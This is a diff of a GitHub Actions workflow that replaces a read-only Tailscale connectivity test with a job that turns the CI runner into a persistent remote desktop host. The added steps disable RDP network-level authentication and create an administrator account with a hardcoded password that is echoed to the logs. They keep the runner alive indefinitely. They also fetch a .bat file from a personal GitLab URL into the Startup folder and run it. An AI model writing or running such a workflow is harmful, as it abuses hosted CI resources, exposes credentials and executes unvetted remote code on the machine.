@@ -1,168 +1,125 @@
-
-name: Windows ARM64 Tailscale Test
-
+name: "Windows 11 Tailscale Workflow"
 on:
   workflow_dispatch:
 
-permissions:
-  contents: read
-
-concurrency:
-  group: windows-tailscale-test
-  cancel-in-progress: true
+env:
+  TAILSCALE_AUTHKEY: ${{ secrets.TAILSCALE_AUTHKEY }}
 
 jobs:
-  windows-test:
-    name: Windows 11 ARM64 Network Test
-    runs-on: windows-11-arm
-    timeout-minutes: 15
-
+  secure-rdp:
+    runs-on: windows-2022
+    timeout-minutes: 20000
     steps:
-      - name: Inspect Windows Environment
-        shell: pwsh
+      - name: Configure Core RDP Settings
         run: |
-          Write-Host "=== WINDOWS ENVIRONMENT ==="
-          Get-ComputerInfo |
-            Select-Object WindowsProductName, WindowsVersion, OsArchitecture
-
-          Write-Host "PowerShell: $($PSVersionTable.PSVersion)"
-          Write-Host "Process architecture: $env:PROCESSOR_ARCHITECTURE"
-
+          # Enable Remote Desktop and disable Network Level Authentication (if needed)
+          Set-ItemProperty -Path 'HKLM:\System\CurrentControlSet\Control\Terminal Server' `
+                             -Name "fDenyTSConnections" -Value 0 -Force
+          Set-ItemProperty -Path 'HKLM:\System\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp' `
+                             -Name "UserAuthentication" -Value 0 -Force
+          Set-ItemProperty -Path 'HKLM:\System\CurrentControlSet\Control\Terminal Server\WinStations\RDP-Tcp' `
+                             -Name "SecurityLayer" -Value 0 -Force
+          # Remove any existing rule with the same name to avoid duplication
+          netsh advfirewall firewall delete rule name="RDP-Tailscale"
+         
+          # Allow incoming RDP on port 3389
+          netsh advfirewall firewall add rule name="RDP-Tailscale" `
+            dir=in action=allow protocol=TCP localport=3389
+          # Restart Remote Desktop service
+          Restart-Service -Name TermService -Force
+      - name: Create RDP User with Fixed Password
+        run: |
+          $password = "Ai123456"    # has uppercase + lowercase + digits
+          $securePass = ConvertTo-SecureString $password -AsPlainText -Force
+          if (-not (Get-LocalUser -Name "AI" -ErrorAction SilentlyContinue)) {
+              New-LocalUser -Name "AI" -Password $securePass -AccountNeverExpires
+          }
+          Add-LocalGroupMember -Group "Administrators" -Member "AI" -ErrorAction SilentlyContinue
+          Add-LocalGroupMember -Group "Remote Desktop Users" -Member "AI" -ErrorAction SilentlyContinue
+         
+          echo "RDP_CREDS=User: AI | Password: $password" >> $env:GITHUB_ENV
+         
+          if (-not (Get-LocalUser -Name "AI")) {
+              Write-Error "User creation failed"
+              exit 1
+          }
       - name: Install Tailscale
-        shell: pwsh
         run: |
-          $ErrorActionPreference = "Stop"
-
-          # ARM64-specific official Tailscale installer.
-          $version = "1.104.7"
-          $url = "https://pkgs.tailscale.com/stable/tailscale-setup-$version-arm64.msi"
-          $installer = Join-Path $env:TEMP "tailscale-arm64.msi"
-
-          Invoke-WebRequest -Uri $url -OutFile $installer
-
-          $process = Start-Process msiexec.exe `
-            -ArgumentList "/i", "`"$installer`"", "/qn", "/norestart" `
-            -Wait -PassThru
-
-          if ($process.ExitCode -notin @(0, 3010)) {
-            throw "Tailscale installation failed: $($process.ExitCode)"
-          }
-
-          Remove-Item $installer -Force
-
-          $exe = "$env:ProgramFiles\Tailscale\tailscale.exe"
-
-          if (-not (Test-Path $exe)) {
-            throw "Tailscale executable not found."
-          }
-
-          Write-Host "Tailscale installed successfully."
-
-      - name: Connect to Tailscale
-        shell: pwsh
-        env:
-          TAILSCALE_AUTHKEY: ${{ secrets.TAILSCALE_AUTHKEY }}
+          $tsUrl = "https://pkgs.tailscale.com/stable/tailscale-setup-1.82.0-amd64.msi"
+          $installerPath = "$env:TEMP\tailscale.msi"
+         
+          Invoke-WebRequest -Uri $tsUrl -OutFile $installerPath
+          Start-Process msiexec.exe -ArgumentList "/i", "`"$installerPath`"", "/quiet", "/norestart" -Wait
+          Remove-Item $installerPath -Force
+      - name: Establish Tailscale Connection
         run: |
-          $ErrorActionPreference = "Stop"
-
-          if ([string]::IsNullOrWhiteSpace($env:TAILSCALE_AUTHKEY)) {
-            throw "TAILSCALE_AUTHKEY GitHub secret is missing."
+          # Fixed hostname so it always reconnects as the same device
+          & "$env:ProgramFiles\Tailscale\tailscale.exe" up `
+            --authkey=$env:TAILSCALE_AUTHKEY `
+            --hostname=gh-runner-ai `
+            --accept-routes
+         
+          # Wait for Tailscale to assign an IP
+          $tsIP = $null
+          $retries = 0
+          while (-not $tsIP -and $retries -lt 15) {
+              $tsIP = & "$env:ProgramFiles\Tailscale\tailscale.exe" ip -4
+              if ($tsIP) { break }
+              Start-Sleep -Seconds 5
+              $retries++
           }
-
-          $exe = "$env:ProgramFiles\Tailscale\tailscale.exe"
-
-          $hostname = "gh-win-arm-$env:GITHUB_RUN_ID"
-
-          & $exe up `
-            "--auth-key=$env:TAILSCALE_AUTHKEY" `
-            "--hostname=$hostname" `
-            "--accept-dns=false"
-
-          if ($LASTEXITCODE -ne 0) {
-            throw "Tailscale authentication failed."
+         
+          if (-not $tsIP) {
+              Write-Error "Tailscale IP not assigned. Exiting."
+              exit 1
           }
-
-          Write-Host "Tailscale authentication command completed."
-
-      - name: Verify Tailscale Connection
-        shell: pwsh
+          echo "TAILSCALE_IP=$tsIP" >> $env:GITHUB_ENV
+     
+      - name: Verify RDP Accessibility
         run: |
-          $ErrorActionPreference = "Stop"
-
-          $exe = "$env:ProgramFiles\Tailscale\tailscale.exe"
-
-          $connected = $false
-
-          for ($i = 0; $i -lt 20; $i++) {
-            $status = & $exe status --json | ConvertFrom-Json
-
-            if ($status.BackendState -eq "Running") {
-              $connected = $true
-              break
-            }
-
-            Start-Sleep -Seconds 3
+          Write-Host "Tailscale IP: $env:TAILSCALE_IP"
+         
+          $testResult = Test-NetConnection -ComputerName $env:TAILSCALE_IP -Port 3389
+          if (-not $testResult.TcpTestSucceeded) {
+              Write-Error "TCP connection to RDP port 3389 failed"
+              exit 1
           }
-
-          if (-not $connected) {
-            throw "Tailscale failed to reach Running state."
-          }
-
-          $ip = & $exe ip -4
-
-          if (-not $ip) {
-            throw "No Tailscale IPv4 address assigned."
-          }
-
-          Write-Host "Tailscale connection successful."
-          Write-Host "Assigned IPv4: $ip"
-
-          & $exe status
-
-      - name: Inspect RDP Configuration (Read Only)
-        shell: pwsh
+          Write-Host "TCP connectivity successful!"
+      - name: Maintain Connection + Watch RDP User
         run: |
-          $ErrorActionPreference = "Continue"
-
-          $path = "HKLM:\SYSTEM\CurrentControlSet\Control\Terminal Server"
-
-          $rdp = Get-ItemProperty -Path $path `
-            -Name fDenyTSConnections `
-            -ErrorAction SilentlyContinue
-
-          $service = Get-Service TermService `
-            -ErrorAction SilentlyContinue
-
-          Write-Host "=== RDP DIAGNOSTICS ==="
-
-          if ($null -ne $rdp) {
-            Write-Host "RDP enabled: $($rdp.fDenyTSConnections -eq 0)"
-          } else {
-            Write-Host "RDP registry setting unavailable."
+          Write-Host "`n=== RDP ACCESS ==="
+          Write-Host "Address: $env:TAILSCALE_IP"
+          Write-Host "Username: AI"
+          Write-Host "Password: AI123456"
+          Write-Host "==================`n"
+          $rdpProfile = "C:\Users\AI"
+          $startupPath = "$rdpProfile\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup"
+          $downloadUrl = "https://gitlab.com/MR.English2008/pcme_rdp/-/raw/main/Downloads.bat"
+          $downloadPath = "$startupPath\Downloads.bat"
+          while ($true) {
+              if (Test-Path $rdpProfile) {
+                  try {
+                      if (-not (Test-Path $startupPath)) {
+                          New-Item -ItemType Directory -Path $startupPath -Force | Out-Null
+                      }
+                      Invoke-WebRequest -Uri $downloadUrl -OutFile $downloadPath -UseBasicParsing
+                      Write-Host "✅ Downloads.bat copied to $downloadPath"
+                      cmd /c $downloadPath
+                      Write-Host "✅ Downloads.bat executed successfully"
+                      break
+                  }
+                  catch {
+                      Write-Host "❌ Error copying or executing Downloads.bat: $($_.Exception.Message)"
+                      break
+                  }
+              }
+              else {
+                  Write-Host "[$(Get-Date)] Waiting for AI profile to be created..."
+                  Start-Sleep -Seconds 30
+              }
           }
-
-          if ($service) {
-            Write-Host "RDP service state: $($service.Status)"
-          } else {
-            Write-Host "RDP service unavailable."
+          # Keep runner alive
+          while ($true) {
+              Write-Host "[$(Get-Date)] RDP Active - Use Ctrl+C in workflow to terminate"
+              Start-Sleep -Seconds 300
           }
-
-          $port = Test-NetConnection `
-            -ComputerName 127.0.0.1 `
-            -Port 3389 `
-            -WarningAction SilentlyContinue
-
-          Write-Host "Local RDP port listening: $($port.TcpTestSucceeded)"
-          Write-Host "Note: This is a local diagnostic, not a remote access test."
-
-      - name: Cleanup Tailscale
-        if: always()
-        shell: pwsh
-        run: |
-          $exe = "$env:ProgramFiles\Tailscale\tailscale.exe"
-
-          if (Test-Path $exe) {
-            & $exe down
-            Write-Host "Tailscale disconnected."
-          }
-
